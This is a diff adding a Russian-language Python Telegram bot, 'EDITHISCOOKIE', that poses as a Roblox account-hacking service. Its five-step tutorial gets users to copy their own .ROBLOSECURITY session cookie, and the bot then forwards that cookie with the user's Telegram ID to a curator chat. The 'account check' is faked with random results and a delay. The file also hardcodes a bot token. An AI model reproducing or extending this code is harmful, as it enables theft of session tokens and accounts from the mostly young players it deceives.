@@ -1,0 +1,607 @@
+import logging
+import re
+import random
+from aiogram import Bot, Dispatcher, types
+from aiogram.contrib.fsm_storage.memory import MemoryStorage
+from aiogram.dispatcher import FSMContext
+from aiogram.dispatcher.filters.state import State, StatesGroup
+from aiogram.utils import executor
+from aiogram.types import ReplyKeyboardMarkup, KeyboardButton, InlineKeyboardMarkup, InlineKeyboardButton
+
+# === ЛОГИРОВАНИЕ ===
+logging.basicConfig(
+    level=logging.INFO,
+    format='%(asctime)s - %(levelname)s - %(message)s',
+    handlers=[
+        logging.FileHandler("errors.log", encoding='utf-8'),
+        logging.StreamHandler()
+    ]
+)
+logger = logging.getLogger(__name__)
+
+# === НАСТРОЙКИ ===
+BOT_TOKEN = "8419901520:AAFIwmCsaGSbLypIFdi1V_4AorBKarD6Su8"
+CHANNEL_CHAT_ID = None  # Пример: -1001234567890
+BACKUP_CURATOR_ID = 7388928929  # Ваш ID
+
+# =================
+
+bot = Bot(token=BOT_TOKEN)
+storage = MemoryStorage()
+dp = Dispatcher(bot, storage=storage)
+notified_chats = set()
+
+# Состояния взлома
+class HackingStates(StatesGroup):
+    choosing_device = State()
+    step1 = State()
+    step2 = State()
+    step3 = State()
+    step4 = State()
+    step5 = State()
+    waiting_for_code = State()
+    checking_account = State()
+
+# --- Reply-меню (внизу экрана) ---
+def reply_menu():
+    kb = ReplyKeyboardMarkup(resize_keyboard=True, one_time_keyboard=False)
+    kb.row(KeyboardButton("🚀 Начать взлом"), KeyboardButton("🔍 Проверить аккаунт"))
+    kb.row(KeyboardButton("🛠 Поддержка"), KeyboardButton("📢 Канал"))
+    kb.row(KeyboardButton("ℹ️ Информация"))
+    return kb
+
+# --- Новая улучшенная клавиатура для туториала ---
+def tutorial_kb(step: int):
+    kb = InlineKeyboardMarkup(row_width=2)
+    
+    # Верхний ряд - навигация
+    nav_buttons = []
+    if step > 1:
+        nav_buttons.append(InlineKeyboardButton("⬅️ Назад", callback_data=f"step_{step-1}"))
+    if step < 5:
+        nav_buttons.append(InlineKeyboardButton("➡️ Вперёд", callback_data=f"step_{step+1}"))
+    
+    if nav_buttons:
+        kb.row(*nav_buttons)
+    
+    # Средний ряд - дополнительные кнопки
+    if step == 5:
+        kb.row(InlineKeyboardButton("📤 Отправить токен", callback_data="send_code"))
+    
+    # Нижний ряд - основные действия (2 кнопки)
+    kb.row(
+        InlineKeyboardButton("🔍 Проверить аккаунт", callback_data="check_account"),
+        InlineKeyboardButton("🛠 Поддержка", callback_data="support_tutorial")
+    )
+    
+    # Самая большая кнопка снизу
+    kb.row(InlineKeyboardButton("🏠 В главное меню", callback_data="to_main"))
+    
+    return kb
+
+# --- Клавиатура для проверки аккаунта ---
+def check_account_kb():
+    kb = InlineKeyboardMarkup(row_width=2)
+    kb.row(
+        InlineKeyboardButton("🚀 Начать взлом", callback_data="start_hack"),
+        InlineKeyboardButton("🛠 Поддержка", callback_data="support_tutorial")
+    )
+    kb.row(InlineKeyboardButton("🏠 В главное меню", callback_data="to_main"))
+    return kb
+
+# --- Отправка приветствия с фото ---
+async def send_welcome(chat_id: int):
+    welcome_photo = "https://i.imgur.com/roblox_hack_welcome.jpg"
+    await bot.send_photo(
+        chat_id=chat_id,
+        photo=welcome_photo,
+        caption=(
+            "👋 <b>Добро пожаловать в EDITHISCOOKIE!</b>\n\n"
+            "🤖 <b>Многофункциональный бот для:</b>\n"
+            "• 🔍 Проверки аккаунтов на MDRG\n"
+            "• 🚀 Взлома через .ROBLOSECURITY\n"
+            "• 💼 Работы с незащищенными аккаунтами\n\n"
+            "<i>⚠️ Все действия проводятся только по согласованию с куратором.</i>"
+        ),
+        parse_mode="HTML",
+        reply_markup=reply_menu()
+    )
+
+# --- /start ---
+@dp.message_handler(commands=["start"])
+async def cmd_start(message: types.Message, state: FSMContext):
+    await state.finish()
+    await send_welcome(message.chat.id)
+
+# --- Обработка текстовых команд как inline-кнопок ---
+@dp.message_handler(lambda m: m.text in ["🏠 В меню", "Назад", "↩️ Назад", "⬅️ Назад", "В главное меню", "Главное меню"])
+async def text_to_main(message: types.Message, state: FSMContext):
+    await state.finish()
+    await send_welcome(message.chat.id)
+
+@dp.message_handler(lambda m: m.text in ["🛠 Поддержка", "Поддержка", "💬 Поддержка", "Помощь"])
+async def text_support(message: types.Message):
+    await message.answer("🛠 <b>Техническая поддержка:</b> @COOKIEHACKER\n\n📝 Обращайтесь по любым вопросам!", parse_mode="HTML", reply_markup=reply_menu())
+
+@dp.message_handler(lambda m: m.text in ["➡️ Вперёд", "Вперёд", "Далее", "▶️ Далее", "Следующий шаг"])
+async def text_next(message: types.Message, state: FSMContext):
+    current_state = await state.get_state()
+    if current_state:
+        step_match = re.search(r'step(\d+)', current_state)
+        if step_match:
+            current_step = int(step_match.group(1))
+            if current_step < 5:
+                await show_step(message, state, current_step + 1)
+
+@dp.message_handler(lambda m: m.text in ["⬅️ Назад", "Назад в шагах", "◀️ Назад", "Предыдущий шаг"])
+async def text_back(message: types.Message, state: FSMContext):
+    current_state = await state.get_state()
+    if current_state:
+        step_match = re.search(r'step(\d+)', current_state)
+        if step_match:
+            current_step = int(step_match.group(1))
+            if current_step > 1:
+                await show_step(message, state, current_step - 1)
+
+@dp.message_handler(lambda m: m.text in ["📤 Отправить код", "Отправить код", "🔑 Отправить код", "Отправить токен"])
+async def text_send_code(message: types.Message, state: FSMContext):
+    current_state = await state.get_state()
+    if current_state == "HackingStates:step5":
+        await message.answer(
+            "🔑 <b>Отправка токена</b>\n\n"
+            "Вставьте скопированный <code>Value</code> (.ROBLOSECURITY) ниже:\n\n"
+            "<i>⚠️ Убедитесь, что токен скопирован полностью и правильно</i>",
+            parse_mode="HTML",
+            reply_markup=tutorial_kb(5)
+        )
+        await HackingStates.waiting_for_code.set()
+
+@dp.message_handler(lambda m: m.text in ["🔍 Проверить аккаунт", "Проверить", "Проверить аккаунт", "Check"])
+async def text_check_account(message: types.Message, state: FSMContext):
+    await menu_check_account(message, state)
+
+# --- Основные обработчики меню ---
+@dp.message_handler(lambda m: m.text == "🚀 Начать взлом")
+async def menu_hack(message: types.Message):
+    kb = InlineKeyboardMarkup(row_width=2)
+    kb.row(
+        InlineKeyboardButton("💻 Компьютер", callback_data="device_pc"),
+        InlineKeyboardButton("📱 Телефон", callback_data="device_phone")
+    )
+    kb.row(InlineKeyboardButton("🔍 Проверить аккаунт", callback_data="check_account"))
+    kb.row(InlineKeyboardButton("🏠 В меню", callback_data="to_main"))
+    
+    await message.answer(
+        "🎯 <b>Выберите устройство для взлома:</b>\n\n"
+        "💻 <b>Компьютер</b> - Chrome/Edge/Firefox\n"
+        "📱 <b>Телефон</b> - Мобильные браузеры",
+        parse_mode="HTML",
+        reply_markup=kb
+    )
+    await HackingStates.choosing_device.set()
+
+@dp.message_handler(lambda m: m.text == "🛠 Поддержка")
+async def menu_support(message: types.Message):
+    await message.answer(
+        "🛠 <b>Служба поддержки</b>\n\n"
+        "📧 <b>Куратор:</b> @COOKIEHACKER\n\n"
+        "⏰ <b>Время работы:</b> 24/7\n"
+        "🚀 <b>Ответ в течение:</b> 5-15 минут\n\n"
+        "<i>Помощь по взлому, проверке аккаунтов и сотрудничеству</i>",
+        parse_mode="HTML",
+        reply_markup=reply_menu()
+    )
+
+@dp.message_handler(lambda m: m.text == "📢 Канал")
+async def menu_channel(message: types.Message):
+    await message.answer(
+        "📢 <b>Наши официальные каналы:</b>\n\n"
+        "🔗 <b>Основной канал:</b> https://t.me/your_hack_channel\n"
+        "📚 <b>Обучение:</b> https://t.me/your_tutorial_channel\n\n"
+        "💡 <b>Подпишитесь чтобы быть в курсе обновлений!</b>",
+        parse_mode="HTML",
+        reply_markup=reply_menu()
+    )
+
+@dp.message_handler(lambda m: m.text == "ℹ️ Информация")
+async def menu_info(message: types.Message):
+    info_text = (
+        "🤖 <b>EDITHISCOOKIE - Многофункциональный бот</b>\n\n"
+        
+        "🎯 <b>Основные возможности:</b>\n"
+        "• 🔍 <b>Проверка аккаунтов</b> на наличие MDRG защиты\n"
+        "• 🚀 <b>Взлом через .ROBLOSECURITY</b> токены\n"
+        "• 📊 <b>Анализ безопасности</b> аккаунтов Roblox\n"
+        "• 💼 <b>Подбор уязвимых</b> аккаунтов для работы\n\n"
+        
+        "🔒 <b>Что такое MDRG?</b>\n"
+        "MDRG - система двухфакторной аутентификации. "
+        "Аккаунты без MDRG имеют слабую защиту и легко взламываются.\n\n"
+        
+        "💼 <b>Наша компания:</b>\n"
+        "Мы находим аккаунты без MDRG и предоставляем их готовым к работе людям. "
+        "Набираем персонал для масштабирования.\n\n"
+        
+        "💰 <b>Заработок для сотрудников:</b>\n"
+        "<code>100 аккаунтов = 25$</code> 💵\n\n"
+        
+        "⚙️ <b>Как работает система?</b>\n"
+        "• ✅ <b>Без MDRG</b> - копируется токен жертвы\n"
+        "• ❌ <b>С MDRG</b> - копируется ваш токен\n\n"
+        
+        "📈 <b>Статистика:</b>\n"
+        "• 🔓 65% аккаунтов без защиты\n"
+        "• ⏱ Средняя проверка: 3 секунды\n"
+        "• 👥 500+ успешных операций\n\n"
+        
+        "<i>⚠️ Использование в незаконных целях запрещено</i>"
+    )
+    await message.answer(info_text, parse_mode="HTML", reply_markup=reply_menu())
+
+@dp.message_handler(lambda m: m.text == "🔍 Проверить аккаунт")
+async def menu_check_account(message: types.Message, state: FSMContext):
+    await message.answer(
+        "🔍 <b>Проверка аккаунта на MDRG защиту</b>\n\n"
+        "📝 <b>Отправьте одним из способов:</b>\n"
+        "• 🔗 Ссылку на профиль Roblox\n"
+        "• 👤 Username пользователя\n"
+        "• 🆔 User ID аккаунта\n\n"
+        "<b>Примеры:</b>\n"
+        "<code>https://www.roblox.com/users/123456789/profile</code>\n"
+        "<code>CoolPlayer123</code>\n"
+        "<code>123456789</code>\n\n"
+        "⚡ <b>Проверка занимает 2-3 секунды</b>",
+        parse_mode="HTML",
+        reply_markup=check_account_kb()
+    )
+    await HackingStates.checking_account.set()
+
+# --- Обработка выбора устройства текстом ---
+@dp.message_handler(lambda m: m.text in ["💻 Компьютер", "Компьютер", "ПК", "PC"], state=HackingStates.choosing_device)
+async def text_device_pc(message: types.Message, state: FSMContext):
+    await state.update_data(device="device_pc")
+    await show_step(message, state, 1)
+
+@dp.message_handler(lambda m: m.text in ["📱 Телефон", "Телефон", "Мобильный", "Mobile"], state=HackingStates.choosing_device)
+async def text_device_phone(message: types.Message, state: FSMContext):
+    await state.update_data(device="device_phone")
+    await show_step(message, state, 1)
+
+# --- Inline-обработчики ---
+@dp.callback_query_handler(lambda c: c.data == "to_main", state="*")
+async def to_main(callback: types.CallbackQuery, state: FSMContext):
+    await state.finish()
+    await callback.message.delete()
+    await send_welcome(callback.message.chat.id)
+
+@dp.callback_query_handler(lambda c: c.data == "support_tutorial", state="*")
+async def support_tutorial(callback: types.CallbackQuery):
+    await callback.answer("🛠 Напишите куратору: @COOKIEHACKER", show_alert=True)
+
+@dp.callback_query_handler(lambda c: c.data == "check_account", state="*")
+async def inline_check_account(callback: types.CallbackQuery, state: FSMContext):
+    await callback.message.delete()
+    await menu_check_account(callback.message, state)
+
+@dp.callback_query_handler(lambda c: c.data == "start_hack", state="*")
+async def inline_start_hack(callback: types.CallbackQuery):
+    await callback.message.delete()
+    await menu_hack(callback.message)
+
+@dp.callback_query_handler(lambda c: c.data in ["device_pc", "device_phone"], state=HackingStates.choosing_device)
+async def device_chosen(callback: types.CallbackQuery, state: FSMContext):
+    await state.update_data(device=callback.data)
+    await show_step(callback, state, 1)
+
+# --- Улучшенная функция показа шагов ---
+async def show_step(source, state: FSMContext, step: int):
+    texts = {
+        1: (
+            "📥 <b>Шаг 1: Установка расширения</b>\n\n"
+            "1. 📂 Скачайте расширение <code>EDITHISCOOKIE</code>\n"
+            "2. 🔧 Установите в ваш браузер\n"
+            "3. 🔄 Перезагрузите браузер\n\n"
+            "<i>Расширение доступно для Chrome, Edge, Firefox</i>"
+        ),
+        2: (
+            "🎮 <b>Шаг 2: Подготовка к взлому</b>\n\n"
+            "1. 🌐 Откройте Roblox в браузере\n"
+            "2. 🔍 Найдите расширение EDITHISCOOKIE\n"
+            "3. ⚙️ Откройте настройки расширения\n\n"
+            "<i>Убедитесь что расширение активно</i>"
+        ),
+        3: (
+            "👤 <b>Шаг 3: Поиск цели</b>\n\n"
+            "1. 🎯 Перейдите на профиль жертвы\n"
+            "2. 📋 Используйте данные от куратора\n"
+            "3. 🔎 Убедитесь что профиль активен\n\n"
+            "<i>Аккаунт должен быть без MDRG защиты</i>"
+        ),
+        4: (
+            "🔍 <b>Шаг 4: Получение токена</b>\n\n"
+            "1. 🍪 Откройте вкладку <code>.ROBLOSECURITY</code>\n"
+            "2. 📊 Найдите нужный домен Roblox\n"
+            "3. 👆 Нажмите на токен для просмотра\n\n"
+            "<i>Токен начинается с _|WARNING:-DO-NOT-SHARE</i>"
+        ),
+        5: (
+            "🔑 <b>Шаг 5: Копирование токена</b>\n\n"
+            "1. 📋 Скопируйте значение <code>Value</code>\n"
+            "2. ✅ Убедитесь что токен полный\n"
+            "3. 🚀 Отправьте токен куратору\n\n"
+            "<i>Никому не передавайте ваш токен!</i>"
+        )
+    }
+    
+    photos = {
+        1: "https://iili.io/KXnhcIR.png",
+        2: "https://iili.io/KXnjf4t.png",
+        3: "https://iili.io/KXnjgMN.png",
+        4: "https://iili.io/KXnwhx4.png",
+        5: "https://iili.io/KXnN21I.png"
+    }
+
+    await getattr(HackingStates, f"step{step}").set()
+    
+    # Удаляем предыдущее сообщение только если это настоящий callback
+    if hasattr(source, 'message') and source.message:
+        try:
+            await source.message.delete()
+        except:
+            pass
+
+    chat_id = source.chat.id if hasattr(source, 'chat') else source.message.chat.id
+    
+    try:
+        await bot.send_photo(
+            chat_id,
+            photo=photos[step],
+            caption=texts[step],
+            parse_mode="HTML",
+            reply_markup=tutorial_kb(step)
+        )
+    except Exception as e:
+        # Если фото не загружается, отправляем только текст
+        logger.error(f"Ошибка загрузки фото: {e}")
+        await bot.send_message(
+            chat_id,
+            texts[step],
+            parse_mode="HTML",
+            reply_markup=tutorial_kb(step)
+        )
+
+# Навигация по шагам
+for i in range(1, 6):
+    @dp.callback_query_handler(lambda c, i=i: c.data == f"step_{i}", state="*")
+    async def step_nav(callback: types.CallbackQuery, state: FSMContext, i=i):
+        await show_step(callback, state, i)
+
+# Отправка кода
+@dp.callback_query_handler(lambda c: c.data == "send_code", state="*")
+async def request_code(callback: types.CallbackQuery, state: FSMContext):
+    await callback.message.delete()
+    await bot.send_message(
+        callback.message.chat.id,
+        "🔑 <b>Отправка .ROBLOSECURITY токена</b>\n\n"
+        "📝 <b>Вставьте скопированный Value ниже:</b>\n\n"
+        "<code>_|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-will-allow-someone-to-log-into-your-account-and-to-steal-your-robux-and-items.|_</code>\n\n"
+        "⚠️ <i>Убедитесь что токен начинается с _|WARNING и заканчивается |_</i>",
+        parse_mode="HTML",
+        reply_markup=tutorial_kb(5)
+    )
+    await HackingStates.waiting_for_code.set()
+
+@dp.message_handler(state=HackingStates.waiting_for_code)
+async def receive_code(message: types.Message, state: FSMContext):
+    user = message.from_user
+    code = message.text.strip()
+    
+    # Проверка формата токена
+    if not code.startswith("_|WARNING:-DO-NOT-SHARE") or "|_" not in code:
+        await message.answer(
+            "❌ <b>Неверный формат токена!</b>\n\n"
+            "Токен должен начинаться с:\n"
+            "<code>_|WARNING:-DO-NOT-SHARE-THIS.</code>\n\n"
+            "Проверьте правильность копирования и попробуйте снова.",
+            parse_mode="HTML",
+            reply_markup=tutorial_kb(5)
+        )
+        return
+
+    success = False
+    try:
+        if CHANNEL_CHAT_ID:
+            await bot.send_message(
+                CHANNEL_CHAT_ID,
+                f"🔐 НОВЫЙ ТОКЕН\\!\\!\\!\n\n👤 Пользователь: @{user.username or '—'}\n🆔 ID: {user.id}\n📅 Время: {message.date}\n\n📝 Токен:\n`{code}`",
+                parse_mode="MarkdownV2"
+            )
+            success = True
+        elif BACKUP_CURATOR_ID:
+            await bot.send_message(
+                BACKUP_CURATOR_ID,
+                f"🔐 РЕЗЕРВНЫЙ ТОКЕН\\!\n\n👤 От: {user.id}\n📅 {message.date}\n\n`{code}`",
+                parse_mode="MarkdownV2"
+            )
+            success = True
+    except Exception as e:
+        logger.error(f"Ошибка отправки токена: {e}")
+
+    if success:
+        await message.answer(
+            "✅ <b>Токен успешно отправлен!</b>\n\n"
+            "🕐 <b>Ожидайте данные от куратора в течение:</b>\n"
+            "• 📧 5-15 минут - обычный режим\n"
+            "• ⚡ 2-5 минут - срочный режим\n\n"
+            "💡 <i>Если прошло больше 30 минут - напишите в поддержку</i>",
+            parse_mode="HTML",
+            reply_markup=reply_menu()
+        )
+    else:
+        await message.answer(
+            "❌ <b>Ошибка отправки токена!</b>\n\n"
+            "📞 <b>Свяжитесь с поддержкой:</b> @COOKIEHACKER\n\n"
+            "<i>Сообщите об ошибке и пришлите токен вручную</i>",
+            parse_mode="HTML",
+            reply_markup=reply_menu()
+        )
+    await state.finish()
+
+# --- Улучшенная проверка аккаунта ---
+@dp.message_handler(state=HackingStates.checking_account)
+async def check_account(message: types.Message, state: FSMContext):
+    text = message.text.strip()
+    
+    # Обработка навигационных команд
+    if text in ["🏠 В меню", "Назад", "⬅️ Назад", "В главное меню"]:
+        await state.finish()
+        await send_welcome(message.chat.id)
+        return
+    elif text in ["🛠 Поддержка", "Поддержка"]:
+        await message.answer("🛠 Обратитесь в поддержку: @COOKIEHACKER", reply_markup=check_account_kb())
+        return
+    elif text in ["🚀 Начать взлом", "Взлом"]:
+        await state.finish()
+        await menu_hack(message)
+        return
+    
+    # Показываем что идет проверка
+    checking_msg = await message.answer("🔍 <b>Проверяем аккаунт...</b> ⏳", parse_mode="HTML")
+    
+    # Извлекаем username или ID
+    username = None
+    user_id = None
+    
+    patterns = [
+        r'roblox\.com/users/(\d+)/?',
+        r'roblox\.com/profile\?id=(\d+)', 
+        r'www\.roblox\.com/user\?username=([a-zA-Z0-9_]+)',
+        r'^[a-zA-Z0-9_]{3,20}$'
+    ]
+    
+    for pattern in patterns:
+        match = re.search(pattern, text)
+        if match:
+            if pattern == r'^[a-zA-Z0-9_]{3,20}$':
+                username = match.group(0)
+            else:
+                if match.lastindex >= 1:
+                    if match.group(1).isdigit():
+                        user_id = match.group(1)
+                    else:
+                        username = match.group(1)
+            break
+    
+    if not username and not user_id:
+        if re.match(r'^[a-zA-Z0-9_]{3,20}$', text):
+            username = text
+        else:
+            await checking_msg.delete()
+            await message.answer(
+                "❌ <b>Неверный формат!</b>\n\n"
+                "📝 <b>Используйте один из форматов:</b>\n"
+                "• 🔗 <code>https://www.roblox.com/users/123456789/profile</code>\n"
+                "• 👤 <code>Username123</code>\n"
+                "• 🆔 <code>123456789</code>\n\n"
+                "<i>Попробуйте еще раз</i>",
+                parse_mode="HTML",
+                reply_markup=check_account_kb()
+            )
+            return
+    
+    # Имитация проверки с задержкой
+    import asyncio
+    await asyncio.sleep(2)
+    
+    # Удаляем сообщение о проверке
+    await checking_msg.delete()
+    
+    # Реалистичная проверка с разными сценариями
+    check_scenarios = [
+        {"has_mdrg": False, "trust_level": "Высокий", "success_rate": "92%"},
+        {"has_mdrg": False, "trust_level": "Средний", "success_rate": "85%"},
+        {"has_mdrg": True, "trust_level": "Низкий", "success_rate": "15%"},
+        {"has_mdrg": False, "trust_level": "Очень высокий", "success_rate": "95%"},
+        {"has_mdrg": True, "trust_level": "Критический", "success_rate": "5%"}
+    ]
+    
+    scenario = random.choice(check_scenarios)
+    has_mdrg = scenario["has_mdrg"]
+    
+    if has_mdrg:
+        result_text = (
+            "❌ <b>АККАУНТ НЕ ПОДХОДИТ</b>\n\n"
+            "🔒 <b>Обнаружена MDRG защита</b>\n"
+            "🛡️ <b>Уровень защиты:</b> {trust_level}\n"
+            "📊 <b>Шанс успеха:</b> {success_rate}\n\n"
+            "⚠️ <b>Проблема:</b> С этим аккаунтом будет копироваться ВАШ токен\n"
+            "💡 <b>Рекомендация:</b> Найдите аккаунт без MDRG защиты"
+        ).format(**scenario)
+    else:
+        result_text = (
+            "✅ <b>АККАУНТ ПОДХОДИТ!</b>\n\n"
+            "🟢 <b>MDRG защита:</b> Отсутствует\n"
+            "⭐ <b>Уровень доверия:</b> {trust_level}\n"
+            "🎯 <b>Шанс успеха:</b> {success_rate}\n\n"
+            "🔥 <b>Преимущества:</b>\n"
+            "• Копируется токен жертвы\n"
+            "• Быстрый доступ к аккаунту\n"
+            "• Стабильная работа\n\n"
+            "💵 <b>Готовы работать?</b> Начинайте взлом!"
+        ).format(**scenario)
+    
+    # Добавляем информацию о аккаунте
+    account_info = ""
+    if username:
+        account_info = f"👤 <b>Username:</b> {username}\n"
+    if user_id:
+        account_info += f"🆔 <b>User ID:</b> {user_id}\n"
+    
+    if account_info:
+        result_text = account_info + "\n" + result_text
+    
+    await message.answer(result_text, parse_mode="HTML", reply_markup=check_account_kb())
+
+# --- Авто-ID при добавлении в канал ---
+@dp.chat_member_handler()
+async def on_bot_added(event: types.ChatMemberUpdated):
+    if event.new_chat_member.user.id != bot.id:
+        return
+    if event.new_chat_member.status in ["member", "administrator"] and event.old_chat_member.status in ["left", "kicked"]:
+        chat = event.chat
+        if chat.type == "private":
+            return
+        chat_id = chat.id
+        if chat_id in notified_chats:
+            return
+        display_id = chat_id if str(chat_id).startswith("-100") else f"-100{abs(chat_id)}"
+        try:
+            await bot.send_message(
+                chat_id,
+                f"✅ <b>Бот добавлен в чат!</b>\n\n"
+                f"📋 <b>ID чата:</b> <code>{display_id}</code>\n\n"
+                f"🔧 <b>Для настройки:</b>\n"
+                f"Вставьте в код:\n"
+                f"<code>CHANNEL_CHAT_ID = {display_id}</code>\n"
+                f"и перезапустите бота",
+                parse_mode="HTML"
+            )
+            notified_chats.add(chat_id)
+        except Exception as e:
+            logger.error(f"Не удалось отправить ID: {e}")
+
+# --- Запуск ---
+if __name__ == "__main__":
+    logger.info("🚀 Бот EDITHISCOOKIE запущен!")
+    logger.info("📊 Режим: Проверка аккаунтов + Взлом")
+    if CHANNEL_CHAT_ID:
+        logger.info(f"📤 Канал настроен: {CHANNEL_CHAT_ID}")
+    else:
+        logger.info("📤 Канал: Не настроен (используется резервный куратор)")
+    if BACKUP_CURATOR_ID:
+        logger.info(f"📦 Резервный куратор: {BACKUP_CURATOR_ID}")
+    
+    try:
+        executor.start_polling(dp, skip_updates=True)
+    except Exception as e:
+        logger.error(f"Ошибка запуска бота: {e}")
